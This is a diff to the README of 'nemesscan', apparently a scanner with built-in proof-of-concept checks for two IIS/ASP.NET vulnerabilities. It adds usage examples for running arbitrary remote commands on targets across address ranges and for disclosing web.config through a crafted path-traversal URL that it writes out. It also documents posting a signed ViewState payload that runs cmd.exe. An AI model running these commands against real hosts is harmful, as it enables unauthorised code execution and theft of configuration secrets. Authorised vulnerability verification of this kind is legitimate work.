@@ -158,17 +158,113 @@ Run it from this directory as `./nemesscan`, or add the directory to `PATH`.
 
 ## Usage
 
+### Basic scanning
+
 ```sh
+# Single host (default ports: 80,443,8080)
 ./nemesscan --target 192.0.2.10
+
+# CIDR range
 ./nemesscan --target 192.0.2.0/24
+
+# Hostname / URL (URL keeps its own port and sends Host/SNI)
 ./nemesscan --target www.example.com
 ./nemesscan --target http://www.example.com
 ./nemesscan --target https://www.example.com
-./nemesscan -f targets.txt --port 80,443,8080
-./nemesscan --target 192.0.2.10 --port 8080-8082 --json
+./nemesscan --target https://www.example.com/app
+
+# File input + custom ports/ranges
+./nemesscan -f targets.txt --port 80,443,8080,8443,8000-8010
+
+# JSON / JSONL output
+./nemesscan --target 192.0.2.10 --json
+./nemesscan --target 192.0.2.10 --jsonl
+```
+
+### PoC verification (authorized testing only)
+
+```sh
+# Enable all built-in PoCs automatically (CVE-2026-142748 + CVE-2026-105519)
 ./nemesscan --target 192.0.2.10 --poc enable
-./nemesscan --target 192.0.2.10 --poc enable --cmd "whoami /all"
-./nemesscan --target 192.0.2.0/24 --fresh
+
+# Select only CVE-2026-105519 disclosure probe
+./nemesscan --target 192.0.2.10 --poc 105519
+
+# Select only CVE-2026-142748 RCE verification
+./nemesscan --target 192.0.2.10 --poc 142748
+
+# Select both explicitly
+./nemesscan --target 192.0.2.10 --poc 142748,105519
+```
+
+### CVE-2026-105519 (IIS path-equivalence source disclosure)
+
+```sh
+# Default automatic probe (tries web.config disclosure)
+./nemesscan --target https://iis.example --poc 105519
+
+# Probe a specific protected file
+./nemesscan --target https://iis.example --poc 105519 --poc-105519-file web.config
+
+# Probe multiple files (stops on first confirmed/preflight-passed result)
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-file connectionstrings.config
+
+# Strict confirmation with expected SHA-256 (upstream-style proof)
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-sha256 <64-hex-sha256-of-web.config>
+
+# Safe ViewState preflight (no gadget payload sent)
+# If web.config is disclosed and contains a literal machineKey, this checks
+# whether a captured __VIEWSTATE passes the legacy SHA1 MAC preflight.
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-viewstate-page /viewstate.aspx
+
+# Explicit RCE payload delivery (authorized testing only, execution unconfirmed)
+# Requires a passed preflight and a command with an observable side effect.
+./nemesscan --target https://iis.example --poc 105519 \
+  --poc-105519-file web.config \
+  --poc-105519-viewstate-page /viewstate.aspx \
+  --poc-105519-rce \
+  --poc-105519-exe "C:\\Windows\\System32\\cmd.exe" \
+  --poc-105519-args "/c whoami > C:\\Windows\\Temp\\cve-2026-105519-marker.txt"
+```
+
+### CVE-2026-142748 (ASP.NET Framework RCE chain)
+
+```sh
+# Fixed whoami verification (default)
+./nemesscan --target 192.0.2.10 --poc 142748
+
+# Run a custom command and print stdout/stderr per host
+./nemesscan --target 192.0.2.10 --poc 142748 --cmd "whoami /all"
+
+# Tune landing/base-path/traversal for non-default targets
+./nemesscan --target https://app.example --poc 142748 \
+  --base-path /owa/auth \
+  --dots 12 \
+  --max-segment 260 \
+  --read-retries 5
+
+# Use a custom WinSxS landing list
+./nemesscan --target 192.0.2.10 --poc 142748 --winsxs-file ./winsxs.txt
+```
+
+### Operational examples
+
+```sh
+# Save PoC audit trail (JSONL, no secret key material)
+./nemesscan --target 192.0.2.0/24 --poc all --audit-log ./poc-audit.jsonl
+
+# Resume-safe scan state (default). Use --fresh to discard previous progress.
+./nemesscan --file targets.txt --poc all
+./nemesscan --file targets.txt --poc all --fresh
+
+# Test/lab assumption mode (headers only, NOT proof of missing patch)
+./nemesscan --target 192.0.2.10 --assume-confirmed
 ```
 
 A target is an IP address, a CIDR prefix, a hostname, or an `http://` / `https://` URL. A file has one target per line. Blank lines and lines starting with `#` are ignored.
@@ -211,29 +307,37 @@ The state file can contain target addresses, account names, and command output, 
 | `--timeout` | HTTP request timeout for the fingerprint and the PoC requests. Default `5s` (100ms–60s). |
 | `--concurrency` | Workers for the connect pool and for the fingerprint pool. Default 256, maximum 512. |
 | `--json` | Write the machine-readable report to stdout. |
+| `--jsonl` | Write one JSON object per result line to stdout. |
 | `--open-only` | Kept for compatibility. The text report already omits per-port lines. |
 | `--assume-confirmed` | Count every exposure candidate as confirmed. Test and lab runs only; headers do not prove the update is missing. |
 | `--fresh` | Ignore and remove saved progress, then start the scan from the beginning. |
-| `--poc` | `--poc enable` runs the check and fills `affected`. Any other value is a usage error. Off by default. |
-| `--cmd` | Command to run instead of `whoami`. Requires `--poc enable`. Its stdout and stderr are printed per host. |
+| `--poc` | PoC selector: `enable`/`all` (all built-in checks), `none`, or comma list (`142748`, `105519`). Off by default. |
+| `--cmd` | Command to run instead of `whoami` for CVE-2026-142748. Requires `--poc enable`/`142748`/`all`. Its stdout and stderr are printed per host. |
 | `--winsxs` | WinSxS landing directory name or page path, repeatable. Replaces the embedded list. |
 | `--winsxs-file` | Read landing candidates from a file instead of the embedded list. |
 | `--base-path` | Application virtual directory, for example `/owa/auth`. Default `/`. |
 | `--dots` | Number of `...` traversal segments. Default 8; raise it for a deep webroot. |
 | `--max-segment` | http.sys `UrlSegmentMaxLength`. Default 260; raise it only if the target changed that registry value. |
 | `--read-retries` | Read-back attempts per landing page. Default 3 (1–10). |
+| `--poc-105519-file` | Protected file to probe for CVE-2026-105519 (repeatable). Default: `web.config`. |
+| `--poc-105519-sha256` | Expected SHA-256 of the protected file for strict CVE-2026-105519 disclosure confirmation. |
+| `--poc-105519-viewstate-page` | Optional ASP.NET page path for safe legacy ViewState MAC preflight (no gadget payload). |
+| `--poc-105519-rce` | Explicit mode: after a passed preflight, POST a signed ViewState payload. Requires `--poc-105519-viewstate-page` and `--poc-105519-exe`; execution must be verified by side effect. |
+| `--poc-105519-exe` | Executable for `--poc-105519-rce` (authorized testing only). |
+| `--poc-105519-args` | Arguments for `--poc-105519-rce`. |
+| `--audit-log` | Append JSONL audit records for PoC actions to this file. |
 
 Ports 443 and 8443 try HTTPS first. Other ports try HTTP, then HTTPS. Redirects are not followed. By default only `GET /` is sent; `--poc enable` adds the two verification requests described below. Connections are direct. TLS certificate checks are disabled because targets are often IP addresses or self-signed servers; for hostname targets the name is still sent for SNI and the `Host` header.
 
 ### PoC check and command execution
 
-`--poc enable` is off by default and only runs on endpoints the fingerprint identified as Microsoft IIS with ASP.NET Framework. An IIS-only endpoint, ASP.NET Core, and a host that did not answer over HTTP are skipped, and their JSON record has no `poc` value.
+`--poc` is off by default. `--poc enable`/`--poc all` runs built-in checks automatically; you can also select `142748`, `105519`, or a comma list.
 
-One run is two requests: the first starts `cmd` on the target, the second reads the output back. Without `--cmd` the command is `whoami`. With `--cmd` it is whatever you passed. Nothing is executed on the machine that runs the scan. Both requests use `--timeout` as their per-request timeout.
+**CVE-2026-142748 (IIS + ASP.NET Framework):** sends the request chain, runs `whoami` (or `--cmd`) and reads output back. Without `--cmd`, a host is `affected` only when a complete account name returns. With `--cmd`, a host is `affected` when the read-back completes.
 
-Without `--cmd`, a host counts as `affected` only when the read-back ends with the marker the command appends and the text before it is a single Windows account name. A truncated temp file, an error page, a reflected payload, or an access-denied message is rejected. With `--cmd`, a host counts as `affected` when the read-back completes, because the command ran to the end.
+**CVE-2026-105519 (IIS):** sends the path-equivalence disclosure probe (`/(X(A))/<file>.js/ssssss/..?\\..\\\?rid=...`). By default it probes `web.config` (`--poc-105519-file` repeatable). If `--poc-105519-sha256` is set, confirmation requires an exact body hash match; otherwise disclosure is confirmed when the crafted response returns ASP.NET config content that direct access did not. Optional `--poc-105519-viewstate-page` runs a safe legacy ViewState MAC preflight (no gadget payload). `--poc-105519-rce` is explicit and only posts a signed payload after a passed preflight; execution must be verified by side effect.
 
-The detection file records only `poc: failed` for a failed check.
+When both apply, 142748 is tried first and 105519 is attempted automatically if 142748 does not confirm. PoC actions can be appended to `--audit-log` (JSONL, no secret key material).
 
 `--cmd` prints one block per host, so the result is readable even on a terminal:
 
